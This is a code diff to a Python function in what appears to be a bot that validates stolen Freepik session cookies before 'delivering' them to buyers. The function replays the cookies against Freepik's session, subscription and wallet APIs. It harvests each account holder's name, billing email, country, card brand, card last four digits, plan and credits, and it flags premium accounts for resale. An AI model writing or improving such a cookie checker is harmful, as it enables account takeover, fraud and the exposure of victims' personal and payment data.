@@ -2200,10 +2200,8 @@ async def process_cookie_check(checking_msg, cookie_content: str):
 
 async def validate_cookie_for_purchase(cookie_content: str, retry_count: int = 2) -> dict:
     """
-    Validate a cookie before delivering to user.
+    Validate a cookie - same logic as /ck command.
     Returns full capture details including username, email, plan, credits, country, etc.
-    Checks multiple times to avoid false negatives.
-    Wrapped in timeout to prevent hanging.
     """
     import json
     import requests
@@ -2225,184 +2223,173 @@ async def validate_cookie_for_purchase(cookie_content: str, retry_count: int = 2
         'card_last4': 'N/A'
     }
     
-    async def do_validation():
-        nonlocal result
+    try:
+        # Parse cookies from content
+        cookies = parse_cookie_content(cookie_content)
         
-        for attempt in range(retry_count):
+        if not cookies:
+            result['error'] = 'Could not parse cookies'
+            return result
+        
+        # Check for GR_TOKEN
+        cookie_str = '; '.join([f"{k}={v}" for k, v in cookies.items()])
+        if 'GR_TOKEN' not in cookie_str:
+            result['error'] = 'Missing GR_TOKEN'
+            return result
+        
+        headers = {
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36',
+            'Accept': 'application/json, text/plain, */*',
+            'sec-ch-ua-platform': '"Windows"',
+            'sec-ch-ua': '"Chromium";v="142", "Google Chrome";v="142", "Not_A Brand";v="99"',
+            'sec-ch-ua-mobile': '?0',
+            'sec-fetch-site': 'same-origin',
+            'sec-fetch-mode': 'cors',
+            'sec-fetch-dest': 'empty',
+            'referer': 'https://www.freepik.com/user/my-subscriptions',
+            'accept-language': 'en-GB,en;q=0.9,it;q=0.8'
+        }
+        
+        # Step 1: Check session
+        def check_freepik_session():
+            return requests.get(
+                "https://www.freepik.com/api/user/session",
+                cookies=cookies,
+                headers=headers,
+                timeout=15
+            )
+        
+        session_resp = await asyncio.to_thread(check_freepik_session)
+        
+        logger.info(f"[Validation] Session API status: {session_resp.status_code}")
+        
+        if session_resp.status_code in [401, 500, 204]:
+            result['error'] = f'Cookie expired ({session_resp.status_code})'
+            return result
+        
+        if session_resp.status_code != 200:
+            result['error'] = f'Request failed ({session_resp.status_code})'
+            return result
+        
+        # Check if response has content
+        response_text = session_resp.text.strip()
+        if not response_text:
+            result['error'] = 'Empty response - invalid'
+            return result
+        
+        try:
+            session_data = session_resp.json()
+        except:
+            result['error'] = 'Invalid JSON response'
+            return result
+        
+        # Extract from nested 'data' structure if present
+        data = session_data.get('data', session_data)
+        is_premium = data.get('premium', False)
+        wallet_id = data.get('wallet_id', '')
+        
+        # Step 2: Get subscription details
+        def get_subscription():
+            return requests.get(
+                "https://www.freepik.com/user/api/my-subscriptions",
+                cookies=cookies,
+                headers=headers,
+                timeout=15
+            )
+        
+        sub_resp = await asyncio.to_thread(get_subscription)
+        
+        if sub_resp.status_code == 200:
             try:
-                # Parse cookies
-                cookies = parse_cookie_content(cookie_content)
+                sub_data = sub_resp.json()
                 
-                if not cookies:
-                    result['error'] = 'Could not parse cookies'
-                    if attempt < retry_count - 1:
-                        await asyncio.sleep(1)
-                        continue
-                    return result
+                # Extract billing info
+                billing = sub_data.get('billing', {})
+                result['username'] = billing.get('customerName', 'N/A')
+                result['country'] = billing.get('customerCountryCode', 'N/A')
+                result['email'] = billing.get('customerBillingEmail', 'N/A')
                 
-                # Check for GR_TOKEN
-                cookie_str = '; '.join([f"{k}={v}" for k, v in cookies.items()])
-                if 'GR_TOKEN' not in cookie_str:
-                    result['error'] = 'Missing GR_TOKEN'
-                    return result
+                # Extract payment method info
+                payment_method = sub_data.get('paymentMethod', {})
+                result['payment_brand'] = payment_method.get('brand') or payment_method.get('humanReadableTypeField', 'N/A')
                 
-                headers = {
-                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36',
-                    'Accept': 'application/json, text/plain, */*',
-                    'sec-ch-ua-platform': '"Windows"',
-                    'sec-ch-ua': '"Chromium";v="142", "Google Chrome";v="142", "Not_A Brand";v="99"',
-                    'sec-ch-ua-mobile': '?0',
-                    'sec-fetch-site': 'same-origin',
-                    'sec-fetch-mode': 'cors',
-                    'sec-fetch-dest': 'empty',
-                    'referer': 'https://www.freepik.com/user/my-subscriptions',
-                    'accept-language': 'en-GB,en;q=0.9,it;q=0.8'
-                }
+                masked_number = payment_method.get('maskedNumber')
+                if masked_number:
+                    result['card_last4'] = masked_number.replace('*', '')
+                else:
+                    result['card_last4'] = payment_method.get('humanReadableValueField', 'N/A')
                 
-                # Check session with retry
-                def check_session():
-                    return requests.get(
-                        "https://www.freepik.com/api/user/session",
-                        cookies=cookies,
-                        headers=headers,
-                        timeout=15
-                    )
+                # Extract purchase/subscription info
+                purchases = sub_data.get('purchases', [])
+                if purchases and len(purchases) > 0:
+                    purchase = purchases[0]
+                    result['status'] = purchase.get('purchaseStatus', 'N/A')
+                    
+                    # Get product info
+                    product = purchase.get('purchaseProduct', {})
+                    result['plan'] = product.get('productName', 'N/A')
+                    
+                    # Check premium based on purchase status
+                    if result['status'] == 'active' and result['plan'] != 'N/A':
+                        is_premium = True
+                    
+                    next_billing = purchase.get('purchaseNextBillingDate', '')
+                    if next_billing:
+                        result['next_billing'] = next_billing.split(' ')[0] if ' ' in next_billing else next_billing.split('T')[0]
                 
-                session_resp = await asyncio.to_thread(check_session)
-                
-                # Retry on temporary errors
-                if session_resp.status_code in [500, 502, 503, 504, 429]:
-                    if attempt < retry_count - 1:
-                        logger.info(f"[Validation] Retry {attempt + 1} due to status {session_resp.status_code}")
-                        await asyncio.sleep(2)
-                        continue
-                    result['error'] = f'Server error ({session_resp.status_code})'
-                    return result
-                
-                if session_resp.status_code in [401, 204]:
-                    result['error'] = f'Cookie expired ({session_resp.status_code})'
-                    return result
-                
-                if session_resp.status_code != 200:
-                    if attempt < retry_count - 1:
-                        await asyncio.sleep(1)
-                        continue
-                    result['error'] = f'API error ({session_resp.status_code})'
-                    return result
-                
-                response_text = session_resp.text.strip()
-                if not response_text:
-                    if attempt < retry_count - 1:
-                        await asyncio.sleep(1)
-                        continue
-                    result['error'] = 'Empty response - invalid'
-                    return result
-                
-                try:
-                    session_data = session_resp.json()
-                except:
-                    if attempt < retry_count - 1:
-                        await asyncio.sleep(1)
-                        continue
-                    result['error'] = 'Invalid API response'
-                    return result
-                
-                # Extract data
-                data = session_data.get('data', session_data)
-                is_premium = data.get('premium', False)
-                wallet_id = data.get('wallet_id', '')
-                
-                result['is_premium'] = is_premium
-                
-                if not is_premium:
-                    result['error'] = 'Account is not premium'
-                    return result
-                
-                # Get subscription details
-                def get_subscription():
-                    return requests.get(
-                        "https://www.freepik.com/user/api/my-subscriptions",
-                        cookies=cookies,
-                        headers=headers,
-                        timeout=15
-                    )
-                
-                sub_resp = await asyncio.to_thread(get_subscription)
-                
-                if sub_resp.status_code == 200:
-                    try:
-                        sub_data = sub_resp.json()
-                        
-                        # Extract billing info
-                        billing = sub_data.get('billing', {})
-                        result['username'] = billing.get('customerName', 'N/A')
-                        result['country'] = billing.get('customerCountryCode', 'N/A')
-                        result['email'] = billing.get('customerBillingEmail', 'N/A')
-                        
-                        # Extract payment method info
-                        payment_method = sub_data.get('paymentMethod', {})
-                        result['payment_brand'] = payment_method.get('brand') or payment_method.get('humanReadableTypeField', 'N/A')
-                        
-                        masked_number = payment_method.get('maskedNumber')
-                        if masked_number:
-                            result['card_last4'] = masked_number.replace('*', '')
-                        else:
-                            result['card_last4'] = payment_method.get('humanReadableValueField', 'N/A')
-                        
-                        # Extract purchase/subscription info
-                        purchases = sub_data.get('purchases', [])
-                        if purchases and len(purchases) > 0:
-                            purchase = purchases[0]
-                            result['status'] = purchase.get('purchaseStatus', 'N/A')
-                            
-                            # Get product info
-                            product = purchase.get('purchaseProduct', {})
-                            result['plan'] = product.get('productName', 'N/A')
-                            
-                            next_billing = purchase.get('purchaseNextBillingDate', '')
-                            if next_billing:
-                                result['next_billing'] = next_billing.split(' ')[0] if ' ' in next_billing else next_billing.split('T')[0]
-                    except Exception as e:
-                        logger.error(f"Error parsing subscription data: {e}")
-                
-                # Get credits if wallet_id exists
-                if wallet_id:
-                    try:
-                        def get_wallet():
-                            return requests.get(
-                                f"https://www.freepik.com/user/api/my-subscriptions/wallet-info/{wallet_id}",
-                                cookies=cookies,
-                                headers=headers,
-                                timeout=10
-                            )
-                        
-                        wallet_resp = await asyncio.to_thread(get_wallet)
-                        if wallet_resp.status_code == 200:
-                            wallet_data = wallet_resp.json()
-                            result['credits'] = wallet_data.get('totalCreditsAvailable', 0)
-                            result['credits_total'] = wallet_data.get('totalCreditsOfPlan', 0)
-                    except:
-                        pass
-                
-                result['valid'] = True
-                return result
+                # Check permissions
+                permissions = sub_data.get('permissions', {})
+                if not permissions.get('isFree', True):
+                    is_premium = True
                 
             except Exception as e:
-                logger.error(f"Cookie validation error (attempt {attempt + 1}): {e}")
-                if attempt < retry_count - 1:
-                    await asyncio.sleep(1)
-                    continue
-                result['error'] = str(e)[:50]
-                return result
+                logger.error(f"Error parsing subscription data: {e}")
         
+        result['is_premium'] = is_premium
+        
+        # Step 3: Get wallet/credits info
+        if wallet_id:
+            try:
+                def get_wallet():
+                    return requests.get(
+                        f"https://www.freepik.com/user/api/my-subscriptions/wallet-info/{wallet_id}",
+                        cookies=cookies,
+                        headers=headers,
+                        timeout=15
+                    )
+                
+                wallet_resp = await asyncio.to_thread(get_wallet)
+                if wallet_resp.status_code == 200:
+                    wallet_data = wallet_resp.json()
+                    result['credits'] = wallet_data.get('totalCreditsAvailable', 0)
+                    result['credits_total'] = wallet_data.get('totalCreditsOfPlan', 0)
+            except Exception as e:
+                logger.error(f"Error fetching wallet info: {e}")
+        
+        # Final premium check
+        if not is_premium:
+            result['error'] = 'Account is not premium'
+            return result
+        
+        # Check if expired based on next_billing date
+        if result['next_billing'] and result['next_billing'] != 'N/A':
+            try:
+                next_date = datetime.strptime(result['next_billing'], '%Y-%m-%d')
+                if next_date < datetime.now():
+                    result['error'] = 'Subscription expired'
+                    return result
+            except:
+                pass
+        
+        result['valid'] = True
         return result
-    
-    # Wrap in timeout (30 seconds max)
-    try:
-        return await asyncio.wait_for(do_validation(), timeout=30)
-    except asyncio.TimeoutError:
-        result['error'] = 'Validation timeout'
-        logger.error("Cookie validation timed out after 30 seconds")
+        
+    except requests.exceptions.Timeout:
+        result['error'] = 'Connection timeout'
+        return result
+    except Exception as e:
+        logger.error(f"Cookie validation error: {e}")
+        result['error'] = str(e)[:50]
         return result
 
 
